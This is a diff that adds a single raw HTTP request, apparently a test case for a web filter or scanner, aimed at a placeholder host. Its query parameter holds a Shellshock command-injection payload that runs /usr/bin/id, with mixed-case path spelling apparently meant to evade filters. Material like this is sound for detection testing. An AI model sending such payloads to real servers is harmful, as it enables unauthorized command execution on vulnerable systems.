@@ -1,0 +1,4 @@
+GET /a?name=()%20{%20:;};%20/uSr/BiN/iD HTTP/1.1
+Host: demo.example.com
+Connection: close
+
